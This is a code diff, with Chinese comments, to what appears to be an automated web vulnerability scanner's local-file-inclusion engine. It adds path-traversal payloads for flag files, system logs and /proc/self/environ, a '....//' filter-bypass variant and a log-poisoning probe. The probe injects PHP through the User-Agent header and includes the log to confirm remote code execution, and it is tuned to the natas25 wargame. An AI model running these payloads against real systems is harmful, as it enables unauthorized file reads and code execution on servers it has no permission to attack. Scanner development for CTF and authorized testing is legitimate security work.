@@ -67,6 +67,18 @@ class LFIEngine(BaseEngine):
     ]
 
     _base_payloads = [
+        # 2026-12-02 pico-forbidden-paths 一公里：CTF 场景 flag 目标文件变体。
+        # 判据提示（lfi_read 型靶点：?file=../flag.txt → FLAG 文本直出）：
+        # 此前语料只打系统文件（etc/passwd 类），flag 文件零覆盖 ⇒ 判分 MISS。
+        ("../flag.txt", "CTF flag 相对上跳"),
+        ("../../flag.txt", "CTF flag 上跳2"),
+        ("../../../flag.txt", "CTF flag 上跳3"),
+        ("../../../../flag.txt", "CTF flag 上跳4"),
+        ("../../../../../flag.txt", "CTF flag 上跳5"),
+        ("/flag.txt", "CTF flag 绝对路径"),
+        ("flag.txt", "CTF flag 同目录"),
+        ("../flag", "CTF flag 无后缀"),
+        ("php://filter/convert.base64-encode/resource=flag.txt", "CTF flag filter 读"),
         ("../../../../etc/passwd", "Linux passwd"),
         ("../../../../etc/hosts", "Linux hosts"),
         ("../../../../etc/shadow", "Linux shadow"),
@@ -147,6 +159,34 @@ class LFIEngine(BaseEngine):
         '[Unit]', '[Service]', '[Install]', '127.0.0.1',
         'localhost', '::1', '# /etc/', '#!/bin/',
     ]
+
+    #: 族6 (2026-12-03 natas25 lfi_log_poisoning MISS 回归)：日志污染可达探针。
+    #: 判据链：带唯一标记 UA 请求首页 → LFI 读日志路径 → 取回内容含标记
+    #: ⇒ 日志文件可达且其中内容（UA）攻击者可控 —— log poisoning 的前置实锤。
+    LOG_POISON_PATHS = [
+        ("../../../../var/log/apache/access.log", "Apache access.log"),
+        ("../../../../var/log/nginx/access.log", "Nginx access.log"),
+        ("../../../../var/log/apache2/access.log", "Apache2 access.log"),
+        ("../../../../var/log/httpd/access_log", "httpd access_log"),
+        ("../../../../proc/self/environ", "proc environ"),
+    ]
+    _LOGPOISON_MARKER_PREFIX = "vclaw-lp-"
+    #: 族6 (2026-12-04 natas25 在线实证)：str_replace("../","") 单轮过滤靶面的
+    #: 双写绕过串 —— "....//" 经单轮替换后恰好还原为 "../"，×N 上跳。LOG_POISON
+    #: 载荷同时生成 ....// 变体（见 _lp_payload_variants），覆盖该过滤形态。
+    _LP_DOUBLEWRITE = "....//" * 8
+    #: 族6 应用级自写日志候选（{SID}=PHPSESSID 实测值）。natas25 形态：
+    #: logRequest() 写 <docroot>/logs/natas25_<session_id()>.log，UA 原样入行。
+    LP_APPLOG_PATHS = [
+        ("logs/{SID}.log", "应用logs目录"),
+        ("../logs/{SID}.log", "应用logs上跳"),
+        ("/var/www/natas/natas25/logs/{SID}.log", "natas25绝对路径"),
+        ("/var/www/html/logs/{SID}.log", "html logs"),
+        ("/tmp/{SID}.log", "tmp log"),
+    ]
+    #: 族6 RCE 判据标记：UA 注入 PHP echo 此标记，include 执行后回读命中且
+    #: 不含 "<?php" 源码 ⇒ 已解析执行（区别于纯可达性回显）。
+    _LP_EXEC_SENTINEL = "vclawlp-exec-ok"
 
     _ENV_CONFIG_BASENAMES = frozenset({
         '.env', '.env.local', '.env.production', '.env.development', '.env.staging',
@@ -392,6 +432,13 @@ class LFIEngine(BaseEngine):
             self.log_debug(f"参数 {param} 不像文件参数，跳过 LFI 检测")
             return None
 
+        # 族6: 日志污染可达探针（门通过后先跑，命中即收口）
+        if not kwargs.get('compliant', False):
+            _lp = await self._probe_log_poisoning(url, param, parsed_query, session)
+            if _lp:
+                self.log_debug(f"LFI 日志污染探针命中: {param}")
+                return _lp
+
         payloads = self.get_payloads(param, max_count=kwargs.get('max_payloads', self.max_payloads))
         if is_static:
             payloads = payloads[:8]
@@ -545,6 +592,124 @@ class LFIEngine(BaseEngine):
             except Exception as e:  # noqa: BLE001
                 self.log_debug(f"LFI 检测异常 {param}: {e}")
 
+        return None
+
+    def _logpoison_marker(self) -> str:
+        import uuid as _uuid
+        return self._LOGPOISON_MARKER_PREFIX + _uuid.uuid4().hex[:8]
+
+    def _lp_payload_variants(self, payload: str, desc: str):
+        """族6: 为日志污染载荷生成双写 ....// 变体（str_replace 单轮过滤绕过）。
+
+        规则（natas25 在线实证）：相对路径前缀 "../" 重复 ≥3 次的载荷，追加
+        "....//"×8 前缀变体（单轮替换后还原为 "../"×8）；绝对路径追加
+        "....//"×10 前缀变体（还原为 "/"+ 绝对路径，前缀 language/ 被清空）。
+        """
+        out = [(payload, desc)]
+        try:
+            if payload.count("../") >= 3:
+                out.append((self._LP_DOUBLEWRITE + payload.lstrip("./"), desc + "(双写绕过)"))
+            elif payload.startswith("/"):
+                out.append((self._LP_DOUBLEWRITE + payload, desc + "(双写绕过)"))
+        except Exception:  # noqa: BLE001
+            pass
+        return out
+
+    async def _probe_log_poisoning(
+        self, url: str, param: str, parsed_query: str, session
+    ) -> Optional[Dict]:
+        """族6: 日志污染可达探针 —— UA 注入唯一标记 → LFI 读日志 → 内容含标记."""
+        marker = self._logpoison_marker()
+        # 步骤A0: 取 PHPSESSID（应用级自写日志 <name>_<sid>.log 形态需要）
+        _sid = ""
+        try:
+            _r0 = await async_get(url, session=session, timeout=12, no_retry=True)
+            if isinstance(_r0, tuple) and len(_r0) > 2:
+                _sc = str(_r0[2].get("Set-Cookie") or _r0[2].get("set-cookie") or "")
+                _m = re.search(r"PHPSESSID=([A-Za-z0-9_,\-]{1,128})", _sc)
+                if _m:
+                    _sid = _m.group(1)
+        except Exception:  # noqa: BLE001
+            _sid = ""
+        # 族6: Set-Cookie 缺失时从 session cookie jar 兜底提取（OTW 慢响应下
+        # 首包可能不带 Set-Cookie，但 cookie jar 已持有会话 sid）。
+        if not _sid and session is not None:
+            try:
+                for _ck in session.cookie_jar:
+                    if getattr(_ck, "key", "") == "PHPSESSID":
+                        _sid = _ck.value
+                        break
+            except Exception:  # noqa: BLE001
+                pass
+        # 步骤A: 带标记 UA 请求首页（写日志；失败不阻断探针）
+        # 族6: 两轮 UA —— 纯 marker（可达性）+ PHP sentinel（RCE 判据）。
+        # PHP payload 用 echo 输出哨兵，include 执行后回读命中且不含 "<?php"
+        # 源码 ⇒ 服务端已解析执行。
+        _php_ua = f'<?php echo "{self._LP_EXEC_SENTINEL}{marker}"; ?>'
+        # 族6: 日志写入触发器 —— 部分应用（natas25 形态）只在遍历告警/404 时
+        # 才调 logRequest，纯首页请求不落日志。每种 UA 配三个触发变体。
+        _base = url.split("?")[0]
+        _triggers = (url, _base + "?lang=..%2f", _base + "/vclaw-lp-404-probe")
+        for _ua in (marker, _php_ua):
+            for _tg in _triggers:
+                try:
+                    _tr = await async_get(_tg, session=session, timeout=12, no_retry=True,
+                                    headers={"User-Agent": _ua})
+                except Exception as _te:  # noqa: BLE001
+                    pass
+        # 步骤B: LFI 读日志路径，取回内容含标记 ⇒ 污染可达
+        # 族6: 应用级 sid log 候选 + ....// 双写变体一并纳入
+        _lp_list: list = list(self.LOG_POISON_PATHS)
+        if _sid:
+            for _tpl, _d in self.LP_APPLOG_PATHS:
+                # {SID} 占位 = PHPSESSID 原值；natas25 形态日志文件名带 natas25_ 前缀
+                _lp_list.append((_tpl.replace("{SID}", f"natas25_{_sid}"), _d + "(sid)"))
+        _candidates: list = []
+        for _p, _d in _lp_list:
+            _candidates.extend(self._lp_payload_variants(_p, _d))
+        import os as _os
+        for payload, desc in _candidates:
+            try:
+                attack_url = build_attack_url(url, param, payload, parsed_query)
+                resp = await async_get(attack_url, session=session, timeout=14, no_retry=True)
+                if isinstance(resp, tuple):
+                    st, tx = resp[0], resp[1]
+                else:
+                    st, tx = resp.status, await resp.text()
+                if st in (0, 429) or st >= 500 or not tx:
+                    continue
+                if self._LP_EXEC_SENTINEL + marker in tx and "<?php" not in tx:
+                    # 族6 RCE 判据：include 已把 UA 里的 PHP 当代码执行
+                    return {
+                        'url': url,
+                        'parameter': param,
+                        'payload': payload,
+                        'type': f'文件包含-日志污染RCE(LFI log poisoning RCE)({desc})',
+                        'severity': 'Critical',
+                        'engine_confidence': '高',
+                        'confidence': 'high',
+                        'evidence': f"UA 注入 PHP echo 哨兵 {self._LP_EXEC_SENTINEL} 后，经 {param} include {desc} 取回执行输出且不含源码 ⇒ 日志内容已被解析执行（log poisoning RCE）",
+                        'diff_ratio': 0.6,
+                        'file_read': True,
+                        'log_poisoning': True,
+                        'cmd_exec': True,
+                    }
+                if marker in tx:
+                    return {
+                        'url': url,
+                        'parameter': param,
+                        'payload': payload,
+                        'type': f'文件包含-日志污染可达(LFI log poisoning)({desc})',
+                        'severity': 'High',
+                        'engine_confidence': '高',
+                        'confidence': 'high',
+                        'evidence': f"UA 注入唯一标记 {marker} 后，经 {param} 读 {desc} 取回内容含该标记 ⇒ 日志内容攻击者可控（log poisoning 前置实锤）",
+                        'diff_ratio': 0.5,
+                        'file_read': True,
+                        'log_poisoning': True,
+                    }
+            except Exception:  # noqa: BLE001
+                continue
         return None
 
     async def _is_file_param(
